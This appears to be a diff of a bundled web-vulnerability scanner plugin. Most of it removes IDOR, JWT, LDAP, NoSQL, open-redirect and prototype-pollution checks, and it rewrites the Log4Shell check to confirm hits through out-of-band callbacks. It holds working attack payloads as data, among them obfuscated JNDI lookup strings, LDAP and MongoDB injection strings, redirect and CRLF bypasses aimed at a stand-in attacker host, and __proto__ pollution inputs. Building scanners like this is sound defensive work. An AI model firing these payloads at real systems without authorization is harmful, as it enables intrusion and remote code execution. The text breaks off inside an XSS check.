-          if (status === 200 && state.baselineStatus === 200 && bodyLength3 > 0 && Math.abs(bodyLength3 - state.baselineBodyLength) > 20) {
-            return done({
-              findings: [
-                {
-                  name: `Potential IDOR in parameter '${param.name}'`,
-                  description: `Parameter \`${param.name}\` (value: \`${param.value}\`) in ${param.source} may be vulnerable to Insecure Direct Object Reference. Changing the value to \`${testValue}\` returned a 200 response with a different body length (${bodyLength3} vs ${state.baselineBodyLength} bytes), suggesting access to a different object.
-
-Manual verification is required to confirm unauthorized access to another user's data.`,
-                  severity: Severity.MEDIUM,
-                  correlation: {
-                    requestID: request.getId(),
-                    locations: []
-                  }
-                }
-              ],
-              state
-            });
-          }
-        }
-      } catch {
-      }
-    }
-    return continueWith({
-      nextStep: "testParams",
-      state: {
-        ...state,
-        currentParamIndex: state.currentParamIndex + 1
-      }
-    });
-  });
-  return {
-    metadata: {
-      id: "idor-pattern",
-      name: "IDOR Pattern Detection",
-      description: "Detects potential Insecure Direct Object References by incrementing/decrementing numeric ID parameters and comparing responses",
-      type: "active",
-      tags: [Tags.IDOR],
-      severities: [Severity.MEDIUM],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: "Infinity"
-      }
-    },
-    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().withQueryKeys().build(),
-    initState: () => ({
-      testParams: [],
-      currentParamIndex: 0,
-      baselineBodyLength: 0,
-      baselineStatus: 200
     }),
     when: (target) => hasParameters(target)
   };
@@ -8014,1016 +7410,531 @@ The response contained \`${CANARY}(\` confirming the callback is reflected.`,
   };
 });
 
-// packages/backend/src/checks/jwt-weak-signing/index.ts
-var JWT_REGEX2 = /eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]*/g;
-function base64UrlDecode(str) {
-  const padded = str.replace(/-/g, "+").replace(/_/g, "/");
-  const padding = padded.length % 4;
-  const withPadding = padding ? padded + "=".repeat(4 - padding) : padded;
-  try {
-    return atob(withPadding);
-  } catch {
-    return "";
-  }
-}
-function parseJwtHeader(token) {
-  const parts = token.split(".");
-  if (parts.length < 2 || parts[0] === void 0) return void 0;
-  const decoded = base64UrlDecode(parts[0]);
-  if (!decoded) return void 0;
-  try {
-    return JSON.parse(decoded);
-  } catch {
-    return void 0;
-  }
-}
-function parseJwtPayload(token) {
-  const parts = token.split(".");
-  if (parts.length < 2 || parts[1] === void 0) return void 0;
-  const decoded = base64UrlDecode(parts[1]);
-  if (!decoded) return void 0;
-  try {
-    return JSON.parse(decoded);
-  } catch {
-    return void 0;
-  }
-}
-var jwt_weak_signing_default = defineCheck(({ step }) => {
-  step("analyzeTokens", (state, context) => {
-    const { request, response } = context.target;
-    const findings = [];
-    const requestId = request.getId();
-    const sources = [];
-    const authHeader = request.getHeader("Authorization")?.[0];
-    if (authHeader) sources.push(authHeader);
-    const responseBody = response?.getBody()?.toText();
-    if (responseBody) sources.push(responseBody);
-    const setCookieHeaders = response?.getHeader("Set-Cookie") ?? [];
-    for (const cookie of setCookieHeaders) {
-      sources.push(cookie);
-    }
-    const tokens = /* @__PURE__ */ new Set();
-    for (const source of sources) {
-      const matches = source.match(JWT_REGEX2);
-      if (matches) {
-        for (const m of matches) tokens.add(m);
-      }
-    }
-    const queryString = request.getQuery();
-    const queryTokens = [];
-    if (queryString) {
-      const qMatches = queryString.match(JWT_REGEX2);
-      if (qMatches) {
-        for (const m of qMatches) {
-          queryTokens.push(m);
-          tokens.add(m);
-        }
-      }
-    }
-    for (const token of tokens) {
-      const header = parseJwtHeader(token);
-      if (!header) continue;
-      if (header.alg === "none" || header.alg === "None" || header.alg === "NONE") {
-        findings.push({
-          name: "JWT Algorithm None",
-          description: `A JWT token with \`alg: "none"\` was detected. This means the token has no signature verification, allowing anyone to forge tokens.
-
-**Token header:**
-\`\`\`json
-${JSON.stringify(header, null, 2)}
-\`\`\``,
-          severity: Severity.CRITICAL,
-          correlation: { requestID: requestId, locations: [] }
-        });
-        continue;
-      }
-      if (header.alg === "HS256" && header.typ === "JWT" && header.kid === void 0) {
-        findings.push({
-          name: "JWT Possibly Weak HMAC Signing",
-          description: `A JWT signed with HS256 without a \`kid\` (Key ID) claim was detected. This may indicate a static shared secret that could be brute-forced.
-
-**Token header:**
-\`\`\`json
-${JSON.stringify(header, null, 2)}
-\`\`\``,
-          severity: Severity.LOW,
-          correlation: { requestID: requestId, locations: [] }
-        });
-      }
-      if (queryTokens.includes(token)) {
-        findings.push({
-          name: "JWT Token in URL Query String",
-          description: `A JWT token was found in the URL query string. Tokens in URLs are logged in browser history, server logs, and referrer headers, leading to token leakage.
-
-**Token prefix:** \`${token.substring(0, 40)}...\``,
-          severity: Severity.MEDIUM,
-          correlation: { requestID: requestId, locations: [] }
-        });
-      }
-      const payload = parseJwtPayload(token);
-      if (payload?.exp !== void 0 && typeof payload.exp === "number") {
-        const now = Math.floor(Date.now() / 1e3);
-        if (payload.exp < now) {
-          findings.push({
-            name: "Expired JWT Token Still Served",
-            description: `A JWT token with an expired \`exp\` claim (${new Date(payload.exp * 1e3).toISOString()}) is still being served by the application. This may indicate missing token expiry validation.
-
-**Token prefix:** \`${token.substring(0, 40)}...\``,
-            severity: Severity.LOW,
-            correlation: { requestID: requestId, locations: [] }
-          });
-        }
-      }
-    }
-    if (findings.length > 0) {
-      return done({ findings, state });
-    }
-    return done({ state });
-  });
-  return {
-    metadata: {
-      id: "jwt-weak-signing",
-      name: "JWT Vulnerability Detection",
-      description: "Detects JWT tokens with algorithm none, weak HMAC signing, URL leakage, and expired tokens",
-      type: "passive",
-      tags: [Tags.JWT, Tags.CRYPTOGRAPHY],
-      severities: [
-        Severity.CRITICAL,
-        Severity.MEDIUM,
-        Severity.LOW
-      ],
-      aggressivity: {
-        minRequests: 0,
-        maxRequests: 0
-      }
-    },
-    dedupeKey: keyStrategy().withHost().withPort().build(),
-    initState: () => ({})
-  };
-});
-
-// packages/backend/src/checks/ldap-injection/index.ts
-var PAYLOADS4 = [
-  "*",
-  "*)(&",
-  "*)(|",
-  ")(cn=*",
-  "*)%00",
-  "*)(uid=*))"
-];
-var SIGNATURES = [
-  "LDAP error",
-  "javax.naming.",
-  "LDAPException",
-  "ldap_search",
-  "No such object",
-  "Invalid DN syntax",
-  "ldap_bind",
-  "Bad search filter"
-];
-var ldap_injection_default = defineCheck(({ step }) => {
-  step("findParameters", (state, context) => {
-    const testParams = extractParameters2(context);
-    if (testParams.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: {
-        ...state,
-        testParams,
-        currentPayloadIndex: 0,
-        currentParamIndex: 0
-      }
-    });
-  });
-  step("testPayloads", async (state, context) => {
-    if (state.testParams.length === 0 || state.currentParamIndex >= state.testParams.length) {
-      return done({ state });
-    }
-    const currentParam = state.testParams[state.currentParamIndex];
-    if (currentParam === void 0) {
-      return done({ state });
-    }
-    if (state.currentPayloadIndex >= PAYLOADS4.length) {
-      const nextParamIndex = state.currentParamIndex + 1;
-      if (nextParamIndex >= state.testParams.length) {
-        return done({ state });
-      }
-      return continueWith({
-        nextStep: "testPayloads",
-        state: {
-          ...state,
-          currentParamIndex: nextParamIndex,
-          currentPayloadIndex: 0
-        }
-      });
-    }
-    const currentPayload = PAYLOADS4[state.currentPayloadIndex];
-    if (currentPayload === void 0) {
-      return done({ state });
-    }
-    const testValue = currentParam.value + currentPayload;
-    const testRequestSpec = currentParam.inject(testValue);
-    const { request: testRequest, response: testResponse } = await context.sdk.requests.send(testRequestSpec);
-    if (testResponse !== void 0) {
-      const responseBody = testResponse.getBody()?.toText();
-      if (responseBody !== void 0) {
-        for (const signature of SIGNATURES) {
-          if (responseBody.includes(signature)) {
-            return done({
-              findings: [
-                {
-                  name: "LDAP Injection in parameter '" + currentParam.name + "'",
-                  description: `Parameter \`${currentParam.name}\` in ${currentParam.source} is vulnerable to LDAP injection. The application returned an LDAP error message.
-
-**Payload used:**
-\`\`\`
-${testValue}
-\`\`\`
-
-**Error signature detected:**
-\`\`\`
-${signature}
-\`\`\``,
-                  severity: Severity.HIGH,
-                  correlation: {
-                    requestID: testRequest.getId(),
-                    locations: []
-                  }
-                }
-              ],
-              state
-            });
-          }
-        }
-      }
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: {
-        ...state,
-        currentPayloadIndex: state.currentPayloadIndex + 1
-      }
-    });
-  });
-  return {
-    metadata: {
-      id: "ldap-injection",
-      name: "LDAP Injection",
-      description: "Detects LDAP injection vulnerabilities by injecting LDAP filter operators and detecting error signatures",
-      type: "active",
-      tags: [Tags.LDAP, Tags.INJECTION],
-      severities: [Severity.HIGH],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: PAYLOADS4.length
-      }
-    },
-    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
-    initState: () => ({
-      testParams: [],
-      currentPayloadIndex: 0,
-      currentParamIndex: 0
-    }),
-    when: (target) => {
-      return hasParameters(target);
-    }
-  };
-});
-
 // packages/backend/src/checks/log4shell/index.ts
-var LOG4J_PAYLOADS = [
-  "${jndi:ldap://127.0.0.1/a}",
-  "${${lower:j}ndi:${lower:l}dap://127.0.0.1/a}",
-  "${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://127.0.0.1/a}",
-  "${jndi:dns://127.0.0.1/a}",
-  "${jndi:rmi://127.0.0.1/a}",
-  "${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO:-:}//127.0.0.1/a}",
-  "${${lower:j}${upper:n}${lower:d}${upper:i}:${lower:l}dap://127.0.0.1/a}"
+var PAYLOAD_TEMPLATES = [
+  (host) => `\${jndi:ldap://${host}/x}`,
+  (host) => `\${jndi:dns://${host}/x}`,
+  (host) => `\${\${lower:j}ndi:\${lower:l}dap://${host}/x}`,
+  (host) => `\${\${::-j}\${::-n}\${::-d}\${::-i}:\${::-l}\${::-d}\${::-a}\${::-p}://${host}/x}`
 ];
 var INJECTABLE_HEADERS = [
   "User-Agent",
   "Referer",
   "X-Forwarded-For",
-  "Accept",
   "X-Api-Version",
-  "Authorization",
   "X-Request-Id",
   "Origin",
   "Accept-Language"
 ];
-var ERROR_SIGNATURES3 = [
+var ERROR_SIGNATURES2 = [
   "log4j",
   "Log4j",
-  "jndi",
   "JndiLookup",
   "InitialContext",
   "JndiManager",
-  "log4j2",
   "org.apache.logging.log4j",
-  "JNDI",
   "NamingException",
   "javax.naming"
 ];
-var log4shell_default = defineCheck(({ step }) => {
-  step("buildTargets", (state, context) => {
-    const targets = [];
-    const params = extractParameters2(context);
-    for (const param of params) {
-      targets.push({ kind: "parameter", param });
-    }
-    for (const headerName of INJECTABLE_HEADERS) {
-      targets.push({ kind: "header", headerName });
-    }
-    if (targets.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: { ...state, targets, currentTargetIndex: 0, currentPayloadIndex: 0 }
-    });
-  });
-  step("testPayloads", async (state, context) => {
-    if (state.currentTargetIndex >= state.targets.length) {
-      return done({ state });
-    }
-    const currentTarget = state.targets[state.currentTargetIndex];
-    if (currentTarget === void 0) return done({ state });
-    if (state.currentPayloadIndex >= LOG4J_PAYLOADS.length) {
-      return continueWith({
-        nextStep: "testPayloads",
-        state: {
-          ...state,
-          currentTargetIndex: state.currentTargetIndex + 1,
-          currentPayloadIndex: 0
-        }
-      });
-    }
-    const payload = LOG4J_PAYLOADS[state.currentPayloadIndex];
-    if (payload === void 0) return done({ state });
-    let testRequestSpec;
-    let targetName;
-    if (currentTarget.kind === "parameter") {
-      testRequestSpec = currentTarget.param.inject(
-        currentTarget.param.value + payload
-      );
-      targetName = `parameter '${currentTarget.param.name}'`;
-    } else {
-      testRequestSpec = context.target.request.toSpec();
-      testRequestSpec.setHeader(currentTarget.headerName, payload);
-      targetName = `header '${currentTarget.headerName}'`;
-    }
-    try {
-      const startTime = Date.now();
-      const { request: testRequest, response: testResponse } = await context.sdk.requests.send(testRequestSpec);
-      const elapsed = Date.now() - startTime;
-      if (testResponse !== void 0) {
-        const responseBody = testResponse.getBody()?.toText() ?? "";
-        for (const sig of ERROR_SIGNATURES3) {
-          if (responseBody.includes(sig)) {
-            return done({
-              findings: [
-                {
-                  name: `Log4Shell (CVE-2021-44228) in ${targetName}`,
-                  description: `The application appears vulnerable to Log4Shell. A JNDI lookup payload injected via ${targetName} triggered a Log4j-related error.
-
-**Payload used:**
-\`\`\`
-${payload}
-\`\`\`
-
-**Error signature:** \`${sig}\`
-
-\u26A0\uFE0F **Critical Impact:** Remote Code Execution via JNDI injection. Attacker can execute arbitrary code on the server.`,
-                  severity: Severity.CRITICAL,
-                  correlation: {
-                    requestID: testRequest.getId(),
-                    locations: []
-                  }
-                }
-              ],
-              state
-            });
-          }
-        }
-        if (elapsed > 1e4) {
-          return done({
-            findings: [
-              {
-                name: `Potential Log4Shell (timing) in ${targetName}`,
-                description: `The application took ${elapsed}ms to respond after JNDI payload injection via ${targetName}. This may indicate DNS/LDAP lookup activity triggered by Log4j.
-
-**Payload used:**
-\`\`\`
-${payload}
-\`\`\`
-
-Manual verification with an out-of-band callback (Burp Collaborator, interactsh) is recommended.`,
-                severity: Severity.CRITICAL,
-                correlation: {
-                  requestID: testRequest.getId(),
-                  locations: []
-                }
-              }
-            ],
-            state
-          });
-        }
-      }
-    } catch {
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: { ...state, currentPayloadIndex: state.currentPayloadIndex + 1 }
-    });
-  });
-  return {
-    metadata: {
-      id: "log4shell",
-      name: "Log4Shell (CVE-2021-44228)",
-      description: "Detects Log4j JNDI injection by testing parameters and headers with obfuscated JNDI lookup payloads",
-      type: "active",
-      tags: [Tags.LOG4J, Tags.RCE, Tags.INJECTION],
-      severities: [Severity.CRITICAL],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: "Infinity"
-      }
-    },
-    dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
-    initState: () => ({ targets: [], currentTargetIndex: 0, currentPayloadIndex: 0 }),
-    when: () => true
-  };
-});
-
-// packages/backend/src/checks/nosql-injection/index.ts
-var NOSQL_PAYLOADS = [
-  "[$ne]=",
-  "[$gt]=",
-  "[$regex]=.*",
-  '{"$gt":""}',
-  '{"$ne":""}',
-  "' || '1'=='1",
-  "';return true;var a='"
-];
-var ERROR_SIGNATURES4 = [
-  "MongoError",
-  "MongoDB",
-  "bson",
-  "$err",
-  "$where",
-  "MongoServerError",
-  "BSONTypeError"
-];
-var SIZE_CHANGE_THRESHOLD = 0.2;
-var nosql_injection_default = defineCheck(({ step }) => {
-  step("findParameters", (state, context) => {
-    const testParams = extractParameters2(context);
-    if (testParams.length === 0) {
-      return done({ state });
-    }
-    const responseBody = context.target.response?.getBody()?.toText();
-    const baselineLength = responseBody?.length ?? 0;
-    return continueWith({
-      nextStep: "testPayloads",
-      state: {
-        ...state,
-        testParams,
-        currentPayloadIndex: 0,
-        currentParamIndex: 0,
-        baselineLength
-      }
-    });
-  });
-  step("testPayloads", async (state, context) => {
-    if (state.testParams.length === 0 || state.currentParamIndex >= state.testParams.length) {
-      return done({ state });
-    }
-    const currentParam = state.testParams[state.currentParamIndex];
-    if (currentParam === void 0) {
-      return done({ state });
-    }
-    if (state.currentPayloadIndex >= NOSQL_PAYLOADS.length) {
-      const nextParamIndex = state.currentParamIndex + 1;
-      if (nextParamIndex >= state.testParams.length) {
-        return done({ state });
-      }
-      return continueWith({
-        nextStep: "testPayloads",
-        state: {
-          ...state,
-          currentParamIndex: nextParamIndex,
-          currentPayloadIndex: 0
-        }
-      });
-    }
-    const currentPayload = NOSQL_PAYLOADS[state.currentPayloadIndex];
-    if (currentPayload === void 0) {
-      return done({ state });
-    }
-    const testValue = currentParam.value + currentPayload;
-    const testRequestSpec = currentParam.inject(testValue);
-    const { request: testRequest, response: testResponse } = await context.sdk.requests.send(testRequestSpec);
-    if (testResponse !== void 0) {
-      const responseBody = testResponse.getBody()?.toText();
-      if (responseBody !== void 0) {
-        for (const signature of ERROR_SIGNATURES4) {
-          if (responseBody.includes(signature)) {
-            return done({
-              findings: [
-                {
-                  name: "NoSQL Injection in parameter '" + currentParam.name + "'",
-                  description: `Parameter \`${currentParam.name}\` in ${currentParam.source} is vulnerable to NoSQL injection. The application returned a MongoDB/NoSQL error message.
-
-**Payload used:**
-\`\`\`
-${testValue}
-\`\`\`
-
-**Error signature detected:**
-\`\`\`
-${signature}
-\`\`\``,
-                  severity: Severity.HIGH,
-                  correlation: {
-                    requestID: testRequest.getId(),
-                    locations: []
-                  }
-                }
-              ],
-              state
-            });
-          }
-        }
-        if (state.baselineLength > 0) {
-          const sizeChange = Math.abs(responseBody.length - state.baselineLength) / state.baselineLength;
-          if (sizeChange > SIZE_CHANGE_THRESHOLD) {
-            return done({
-              findings: [
-                {
-                  name: "Potential NoSQL Injection in parameter '" + currentParam.name + "'",
-                  description: `Parameter \`${currentParam.name}\` in ${currentParam.source} may be vulnerable to NoSQL injection. The response size changed significantly (${Math.round(sizeChange * 100)}%) when a NoSQL operator payload was injected.
-
-**Payload used:**
-\`\`\`
-${testValue}
-\`\`\`
-
-**Baseline size:** ${state.baselineLength} bytes
-**Injected size:** ${responseBody.length} bytes`,
-                  severity: Severity.HIGH,
-                  correlation: {
-                    requestID: testRequest.getId(),
-                    locations: []
-                  }
-                }
-              ],
-              state
-            });
-          }
-        }
-      }
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: {
-        ...state,
-        currentPayloadIndex: state.currentPayloadIndex + 1
-      }
-    });
-  });
-  return {
-    metadata: {
-      id: "nosql-injection",
-      name: "NoSQL Injection (MongoDB)",
-      description: "Detects MongoDB NoSQL injection via operator injection and JavaScript injection payloads",
-      type: "active",
-      tags: [Tags.NOSQL, Tags.INJECTION],
-      severities: [Severity.HIGH],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: "Infinity"
-      }
-    },
-    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
-    initState: () => ({
-      testParams: [],
-      currentPayloadIndex: 0,
-      currentParamIndex: 0,
-      baselineLength: 0
-    }),
-    when: (target) => {
-      return hasParameters(target);
-    }
-  };
-});
-
-// packages/backend/src/checks/open-redirect-advanced/index.ts
-var REDIRECT_KEYWORDS = [
-  "url",
-  "redirect",
-  "next",
-  "return",
-  "goto",
-  "target",
-  "destination",
-  "forward",
-  "rurl",
-  "out",
-  "view",
-  "link",
-  "ref",
-  "returnto",
-  "return_url",
-  "redirect_uri",
-  "continue",
-  "callback"
-];
-var ATTACKER3 = "evil-scanner.invalid";
-var PAYLOADS5 = [
-  { payload: `https://${ATTACKER3}`, description: "Absolute HTTPS URL" },
-  { payload: `http://${ATTACKER3}`, description: "Absolute HTTP URL" },
-  { payload: `//${ATTACKER3}`, description: "Protocol-relative URL" },
-  { payload: `\\/\\/${ATTACKER3}`, description: "Escaped slashes bypass" },
-  { payload: `/\\${ATTACKER3}`, description: "Mixed slash/backslash" },
-  { payload: `///${ATTACKER3}`, description: "Triple slash" },
-  { payload: `////${ATTACKER3}`, description: "Quadruple slash" },
-  { payload: `//${ATTACKER3}/%2f%2e%2e`, description: "Encoded dot-dot after host" },
-  { payload: `//${ATTACKER3}@legitimate.com`, description: "Userinfo bypass @" },
-  { payload: `https://${ATTACKER3}%60legitimate.com`, description: "Backtick bypass" },
-  { payload: `https://${ATTACKER3}%0d%0a`, description: "CRLF in redirect" },
-  { payload: `/%0d%0aLocation:%20http://${ATTACKER3}`, description: "Header injection redirect" },
-  { payload: `javascript:alert(1)`, description: "JavaScript protocol handler" },
-  { payload: `data:text/html,<script>alert(1)</script>`, description: "Data URI redirect" },
-  { payload: `//google%E3%80%82com`, description: "Unicode fullwidth dot bypass" },
-  { payload: `/${ATTACKER3}`, description: "Single slash + domain" },
-  { payload: `https:${ATTACKER3}`, description: "Missing slashes in scheme" }
-];
-function isSuspiciousParam(name, value) {
-  const lower = name.toLowerCase();
-  const hasKeyword = REDIRECT_KEYWORDS.some((kw) => lower.includes(kw));
-  const hasUrlInValue = value.startsWith("http://") || value.startsWith("https://") || value.startsWith("/");
-  return hasKeyword || hasUrlInValue;
+function targetLabel(target) {
+  return target.kind === "parameter" ? `parameter '${target.param.name}'` : `header '${target.headerName}'`;
 }
-var open_redirect_advanced_default = defineCheck(({ step }) => {
-  step("findParameters", (state, context) => {
-    const allParams = extractParameters2(context);
-    const testParams = allParams.filter(
-      (p) => isSuspiciousParam(p.name, p.value)
-    );
-    if (testParams.length === 0) {
-      return done({ state });
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: { ...state, testParams, currentParamIndex: 0, currentPayloadIndex: 0 }
+function createLog4ShellCheck(providerFactory = createOobProvider) {
+  return defineCheck(({ step }) => {
+    step("build", (state, context) => {
+      const targets = [];
+      for (const param of extractParameters2(context)) targets.push({ kind: "parameter", param });
+      for (const headerName of INJECTABLE_HEADERS) targets.push({ kind: "header", headerName });
+      if (targets.length === 0) return done({ state });
+      return continueWith({ nextStep: "health", state: { ...state, targets, targetIndex: 0, payloadIndex: 0 } });
     });
-  });
-  step("testPayloads", async (state, context) => {
-    if (state.currentParamIndex >= state.testParams.length) {
-      return done({ state });
-    }
-    const currentParam = state.testParams[state.currentParamIndex];
-    if (currentParam === void 0) {
-      return done({ state });
-    }
-    let maxPayloads = PAYLOADS5.length;
-    if (context.config.aggressivity === ScanAggressivity.LOW) {
-      maxPayloads = 4;
-    } else if (context.config.aggressivity === ScanAggressivity.MEDIUM) {
-      maxPayloads = 9;
-    }
-    if (state.currentPayloadIndex >= maxPayloads) {
-      const nextParamIndex = state.currentParamIndex + 1;
-      if (nextParamIndex >= state.testParams.length) {
-        return done({ state });
-      }
-      return continueWith({
-        nextStep: "testPayloads",
-        state: {
-          ...state,
-          currentParamIndex: nextParamIndex,
-          currentPayloadIndex: 0
+    step("health", async (state, context) => {
+      const motor = context.config.motor;
+      if (motor === void 0) return continueWith({ nextStep: "probe", state: { ...state, oob: false, host: "" } });
+      try {
+        const provider = await providerFactory(motor.oob);
+        const healthy = await provider.healthCheck(provider.zone);
+        if (healthy) {
+          const host = provider.createUniqueHost("log4shell", "log4shell");
+          return continueWith({ nextStep: "probe", state: { ...state, oob: true, host } });
         }
-      });
-    }
-    const payloadConfig = PAYLOADS5[state.currentPayloadIndex];
-    if (payloadConfig === void 0) {
-      return done({ state });
-    }
-    const requestSpec = currentParam.inject(payloadConfig.payload);
-    const { request, response } = await context.sdk.requests.send(requestSpec);
-    if (response !== void 0) {
-      const statusCode = response.getCode();
-      const locationHeader = response.getHeader("location")?.[0];
-      let redirectTarget;
-      if (statusCode >= 300 && statusCode < 400 && locationHeader) {
-        redirectTarget = locationHeader;
+      } catch {
       }
-      if (redirectTarget === void 0) {
-        const body = response.getBody()?.toText();
-        if (body !== void 0) {
-          const metaMatch = body.match(
-            /content\s*=\s*["']\d+;\s*url\s*=\s*([^"']+)/i
+      return continueWith({ nextStep: "probe", state: { ...state, oob: false, host: "" } });
+    });
+    step("probe", async (state, context) => {
+      if (state.targetIndex >= state.targets.length) return done({ state });
+      const target = state.targets[state.targetIndex];
+      if (target === void 0) return done({ state });
+      if (state.payloadIndex >= PAYLOAD_TEMPLATES.length) {
+        return continueWith({ nextStep: "probe", state: { ...state, targetIndex: state.targetIndex + 1, payloadIndex: 0 } });
+      }
+      const callbackHost = state.oob ? `t${state.targetIndex}.${state.host}` : "127.0.0.1";
+      const payload = PAYLOAD_TEMPLATES[state.payloadIndex](callbackHost);
+      const label = targetLabel(target);
+      let spec;
+      if (target.kind === "parameter") {
+        spec = target.param.inject(target.param.value + payload);
+      } else {
+        spec = context.target.request.toSpec();
+        spec.setHeader(target.headerName, payload);
+      }
+      try {
+        const { request, response } = await context.sdk.requests.send(spec);
+        if (state.oob) {
+          const motor = context.config.motor;
+          const provider = await providerFactory(motor.oob);
+          const events = await pollEventsSince(
+            provider,
+            motor.oob,
+            provider.zone,
+            Date.now() - 5e3,
+            (event) => event.hostname === callbackHost || event.hostname.endsWith(`.${state.host}`)
           );
-          if (metaMatch?.[1]) {
-            redirectTarget = metaMatch[1];
-          }
-        }
-      }
-      if (redirectTarget !== void 0) {
-        const hasAttacker = redirectTarget.includes(ATTACKER3) || redirectTarget.startsWith("javascript:") || redirectTarget.startsWith("data:");
-        if (hasAttacker) {
-          return done({
-            findings: [
-              {
-                name: `Open Redirect in parameter '${currentParam.name}'`,
-                description: `Parameter \`${currentParam.name}\` in ${currentParam.source} allows redirect to an attacker-controlled destination.
+          if (events.length > 0) {
+            return done({
+              findings: [{
+                name: `Log4Shell (CVE-2021-44228) in ${label}`,
+                description: `A unique JNDI callback was received after injecting a Log4j lookup via ${label}, confirming server-side evaluation of attacker-controlled \`\${jndi:...}\` \u2014 remote code execution.
 
-**Payload used:**
-\`\`\`
-${payloadConfig.payload}
-\`\`\`
-
-**Redirect target:** \`${redirectTarget}\`
-**Technique:** ${payloadConfig.description}`,
-                severity: Severity.MEDIUM,
-                correlation: {
-                  requestID: request.getId(),
-                  locations: []
-                }
-              }
-            ],
-            state
-          });
-        }
-      }
-    }
-    return continueWith({
-      nextStep: "testPayloads",
-      state: {
-        ...state,
-        currentPayloadIndex: state.currentPayloadIndex + 1
-      }
-    });
-  });
-  return {
-    metadata: {
-      id: "open-redirect-advanced",
-      name: "Advanced Open Redirect",
-      description: "Detects open redirect with protocol-relative, escaped slash, unicode, CRLF, javascript:, and data: URI bypass techniques",
-      type: "active",
-      tags: [Tags.OPEN_REDIRECT, Tags.REDIRECT],
-      severities: [Severity.MEDIUM],
-      aggressivity: {
-        minRequests: 1,
-        maxRequests: "Infinity"
-      }
-    },
-    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
-    initState: () => ({
-      testParams: [],
-      currentParamIndex: 0,
-      currentPayloadIndex: 0
-    }),
-    when: (target) => {
-      const query = target.request.getQuery();
-      return query !== void 0 && query !== "";
-    }
-  };
-});
-
-// packages/backend/src/checks/prototype-pollution/index.ts
-var POLLUTION_PAYLOADS = [
-  "__proto__[polluted]=true",
-  "constructor[prototype][polluted]=true",
-  "__proto__.polluted=true"
-];
-var STATUS_PAYLOAD = "__proto__[status]=510";
-var prototype_pollution_default = defineCheck(({ step }) => {
-  step("testPollution", async (state, context) => {
-    if (state.currentPayloadIndex >= POLLUTION_PAYLOADS.length) {
-      return continueWith({
-        nextStep: "testStatusOverride",
-        state
-      });
-    }
-    const payload = POLLUTION_PAYLOADS[state.currentPayloadIndex];
-    if (payload === void 0) {
-      return done({ state });
-    }
-    const spec = context.target.request.toSpec();
-    const currentQuery = context.target.request.getQuery();
-    const separator = currentQuery ? "&" : "";
-    spec.setQuery(currentQuery + separator + payload);
-    const { request, response } = await context.sdk.requests.send(spec);
-    if (response !== void 0) {
-      const body = response.getBody()?.toText();
-      if (body !== void 0 && (body.includes('"polluted":true') || body.includes('"polluted":"true"') || body.includes("'polluted':true"))) {
-        return done({
-          findings: [
-            {
-              name: "Prototype Pollution via Query Parameters",
-              description: `The server is vulnerable to prototype pollution. Injecting \`${payload}\` into query parameters caused the polluted property to appear in the response.
-
-**Payload used:**
+**Payload:**
 \`\`\`
 ${payload}
 \`\`\`
 
-This can lead to property injection, denial of service, or in some cases remote code execution depending on how the polluted object is used.`,
+Callback host: ${callbackHost}
+Request ID: ${request.getId()}`,
+                severity: Severity.CRITICAL,
+                validationStatus: "validated",
+                correlation: { requestID: request.getId(), locations: [] }
+              }],
+              state
+            });
+          }
+        }
+        const body = response?.getBody()?.toText() ?? "";
+        const sig = ERROR_SIGNATURES2.find((signature) => body.includes(signature));
+        if (sig !== void 0) {
+          return done({
+            findings: [{
+              name: `Potential Log4Shell (in-band signal) in ${label}`,
+              description: `A Log4j/JNDI error signature (\`${sig}\`) surfaced after injecting a lookup via ${label}. This indicates Log4j is in the request path but does not, on its own, prove code execution. Confirm with an out-of-band callback.
+
+**Payload:**
+\`\`\`
+${payload}
+\`\`\``,
               severity: Severity.HIGH,
-              correlation: {
-                requestID: request.getId(),
-                locations: []
-              }
-            }
-          ],
+              validationStatus: "suspected",
+              correlation: { requestID: request.getId(), locations: [] }
+            }],
+            state
+          });
+        }
+      } catch {
+      }
+      return continueWith({ nextStep: "probe", state: { ...state, payloadIndex: state.payloadIndex + 1 } });
+    });
+    return {
+      metadata: {
+        id: "log4shell",
+        name: "Log4Shell (CVE-2021-44228)",
+        description: "Confirms Log4j JNDI injection via a unique OOB callback (parameters and headers); falls back to in-band signatures as a candidate",
+        type: "active",
+        tags: [Tags.LOG4J, Tags.RCE, Tags.INJECTION],
+        severities: [Severity.CRITICAL, Severity.HIGH],
+        aggressivity: { minRequests: 1, maxRequests: "Infinity" }
+      },
+      dedupeKey: keyStrategy().withHost().withPort().withPath().build(),
+      initState: () => ({ targets: [], targetIndex: 0, payloadIndex: 0, host: "", oob: false }),
+      when: () => true
+    };
+  });
+}
+var log4shell_default = createLog4ShellCheck();
+
+// packages/backend/src/services/browser/service.ts
+var BrowserService = class {
+  constructor(config) {
+    this.config = config;
+  }
+  profileDirectory = "";
+  closed = false;
+  pages = /* @__PURE__ */ new Set();
+  async open(_url) {
+    void this.config;
+    void this.pages;
+    throw new Error("Headless browser automation is not available in the Caido sandbox runtime");
+  }
+  async close() {
+    this.closed = true;
+    this.pages.clear();
+  }
+};
+
+// packages/backend/src/checks/_definitions/client-identity.ts
+var defaultBrowserFactory = (config) => new BrowserService(config);
+function createXssCheck(browserFactory = defaultBrowserFactory) {
+  return defineCheck(({ step }) => {
+    step("browser", async (state, context) => {
+      if (context.config.motor?.browser.enabled === false) {
+        const reflTarget = new URL(context.target.request.getUrl());
